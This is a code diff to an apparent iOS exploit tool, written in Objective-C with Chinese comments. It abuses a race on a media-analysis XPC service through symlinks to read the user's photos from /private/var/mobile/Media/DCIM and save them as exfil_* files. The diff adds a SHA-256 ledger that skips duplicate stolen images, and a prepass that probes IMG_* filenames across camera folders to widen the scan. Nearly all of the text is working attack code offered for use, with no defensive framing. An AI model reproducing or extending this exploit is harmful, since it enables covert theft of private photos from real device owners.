@@ -18,6 +18,7 @@ static uint64_t g_lastBaselineIno = 0;
 
 #import "MediaAnalysisRace.h"
 #import "WQHotdog.h"
+#import <CommonCrypto/CommonDigest.h>
 #import <UIKit/UIKit.h>
 #import <dlfcn.h>
 #import <objc/message.h>
@@ -89,6 +90,60 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
                      requestID:(int)requestID
                       andReply:(void (^)(id, id))reply;
 @end
+
+static NSMutableSet<NSString *> *gAlbumLedger = nil;
+
+static NSString *madLedgerPath(void)
+{
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    return docs ? [docs stringByAppendingPathComponent:@"album_ledger.txt"] : nil;
+}
+
+static void madLedgerLoad(void)
+{
+    if (gAlbumLedger) return;
+    gAlbumLedger = [NSMutableSet set];
+    NSString *p = madLedgerPath();
+    if (!p) return;
+    NSString *s = [NSString stringWithContentsOfFile:p encoding:NSUTF8StringEncoding error:nil];
+    for (NSString *line in [s componentsSeparatedByCharactersInSet:[NSCharacterSet newlineCharacterSet]]) {
+        if (line.length) [gAlbumLedger addObject:line];
+    }
+}
+
+static BOOL madLedgerHas(NSString *h)
+{
+    madLedgerLoad();
+    return h.length ? [gAlbumLedger containsObject:h] : NO;
+}
+
+static void madLedgerAdd(NSString *h)
+{
+    madLedgerLoad();
+    if (!h.length || [gAlbumLedger containsObject:h]) return;
+    [gAlbumLedger addObject:h];
+    NSString *p = madLedgerPath();
+    if (!p) return;
+    NSString *line = [h stringByAppendingString:@"
+"];
+    NSFileHandle *fh = [NSFileHandle fileHandleForWritingAtPath:p];
+    if (!fh) { [line writeToFile:p atomically:YES encoding:NSUTF8StringEncoding error:nil]; return; }
+    @try {
+        [fh seekToEndOfFile];
+        [fh writeData:[line dataUsingEncoding:NSUTF8StringEncoding]];
+    } @catch (NSException *e) {}
+    [fh closeFile];
+}
+
+static NSString *madSHA256Hex(NSData *d)
+{
+    if (!d.length) return nil;
+    unsigned char digest[CC_SHA256_DIGEST_LENGTH];
+    CC_SHA256(d.bytes, (CC_LONG)d.length, digest);
+    NSMutableString *s = [NSMutableString stringWithCapacity:CC_SHA256_DIGEST_LENGTH * 2];
+    for (int i = 0; i < CC_SHA256_DIGEST_LENGTH; i++) [s appendFormat:@"%02x", digest[i]];
+    return s;
+}
 
 @interface MediaAnalysisRaceRunner : NSObject
 @end
@@ -719,9 +774,14 @@ const char *MediaAnalysisRaceSummary(void) { return gMADSummary; }
                                                attributes:nil
                                                     error:nil];
     NSString *base = [target lastPathComponent];
-
-    NSString *pngPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.png", base]];
-    [UIImagePNGRepresentation(img) writeToFile:pngPath atomically:YES];
+    NSData *pngData = UIImagePNGRepresentation(img);
+    NSString *sha = madSHA256Hex(pngData);
+    BOOL dup = (sha && madLedgerHas(sha));
+    if (!dup && pngData) {
+        NSString *pngPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.png", base]];
+        [pngData writeToFile:pngPath atomically:YES];
+        if (sha) madLedgerAdd(sha);
+    }
 
     if (text.length) {
         NSString *txtPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.txt", base]];
@@ -738,6 +798,56 @@ const char *MediaAnalysisRaceSummary(void) { return gMADSummary; }
     @synchronized (self) {
         return ++_reqID;
     }
+}
+
+// PREPASS_433：目标 PhotoCollector 的 prepass 思路——先稀疏探一遍该目录
+// 实际存在的 IMG_* 编号（命中即记录 maxHit），没命中任何文件就跳过整个目录；
+// 后续阶段窗口按 maxHit 动态放宽（不再写死 1..300）。
+- (int)prepassFolder:(int)folder
+                 tmp:(NSString *)tmp
+               decoy:(NSData *)decoyData
+              maxHit:(int *)outMaxHit
+{
+    NSMutableArray<NSNumber *> *idxs = [NSMutableArray array];
+    for (int i = 1; i <= 30; i++) [idxs addObject:@(i)];
+    for (int i = 40; i <= 100; i += 10) [idxs addObject:@(i)];
+    for (int i = 150; i <= 300; i += 50) [idxs addObject:@(i)];
+    for (int i = 400; i <= 1000; i += 100) [idxs addObject:@(i)];
+    [idxs addObject:@(1500)];
+    [idxs addObject:@(2000)];
+    [idxs addObject:@(3000)];
+
+    int hits = 0;
+    int maxHit = 0;
+    for (NSNumber *n in idxs) {
+        if (self->_silentStreak >= 200) break;
+        int idx = [n intValue];
+        BOOL got = NO;
+        for (NSString *ext in @[@"HEIC", @"JPG"]) {
+            if (got) break;
+            @autoreleasepool {
+                NSString *name = [NSString stringWithFormat:@"IMG_%04d.%@", idx, ext];
+                NSString *target = [NSString stringWithFormat:
+                    @"/private/var/mobile/Media/DCIM/%dAPPLE/%@", folder, name];
+                NSString *tag = [NSString stringWithFormat:@"pp_%d_%d_%@", folder, idx, ext];
+                NSString *symlinkPath = [tmp stringByAppendingPathComponent:
+                    [NSString stringWithFormat:@"ppl_%@", tag]];
+                NSString *racePath = [tmp stringByAppendingPathComponent:
+                    [NSString stringWithFormat:@"ppr_%@", tag]];
+                if ([self tryExfil:target racePath:racePath symlinkPath:symlinkPath
+                         decoyData:decoyData delay:0]) {
+                    got = YES;
+                    hits += 1;
+                    if (idx > maxHit) maxHit = idx;
+                }
+            }
+        }
+    }
+    if (outMaxHit) *outMaxHit = maxHit;
+    [self log:[NSString stringWithFormat:
+        @"[MAD] dir %d prepass maxHit=%d hits=%d probes=%lld replies=%lld",
+        folder, maxHit, hits, _probes, _replies]];
+    return hits;
 }
 
 // PHASED_430：目标 PhotoCollector 口径的分阶段窄窗口扫描。
@@ -819,17 +929,26 @@ const char *MediaAnalysisRaceSummary(void) { return gMADSummary; }
 
     @synchronized (self) { _probes = 0; _replies = 0; _silentStreak = 0; _hits = 0; }
 
-    NSArray<NSDictionary *> *phases = @[
-        @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(300)},
-        @{@"prefixes": @[@"IMG_E%04d", @"PANO_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(120)},
-        @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"JPEG", @"PNG"], @"cap": @(120)},
-    ];
     int scanned = 0;
     int exfiled = 0;
     CFAbsoluteTime t0 = CFAbsoluteTimeGetCurrent();
     BOOL aborted = NO;
 
     for (int folder = 100; folder <= 109 && !aborted; folder++) {
+        int ppMax = 0;
+        int ppHits = [self prepassFolder:folder tmp:tmp decoy:decoyData maxHit:&ppMax];
+        if (ppHits == 0) {
+            [self log:[NSString stringWithFormat:
+                @"[MAD] dir %d: prepass found no files; skipped", folder]];
+            continue;
+        }
+        int capA = ppMax > 300 ? ppMax : 300;
+        if (capA > 3000) capA = 3000;
+        NSArray<NSDictionary *> *phases = @[
+            @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(capA)},
+            @{@"prefixes": @[@"IMG_E%04d", @"PANO_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(120)},
+            @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"JPEG", @"PNG"], @"cap": @(120)},
+        ];
         for (NSDictionary *ph in phases) {
             NSArray<NSString *> *prefixes = ph[@"prefixes"];
             NSArray<NSString *> *exts = ph[@"exts"];
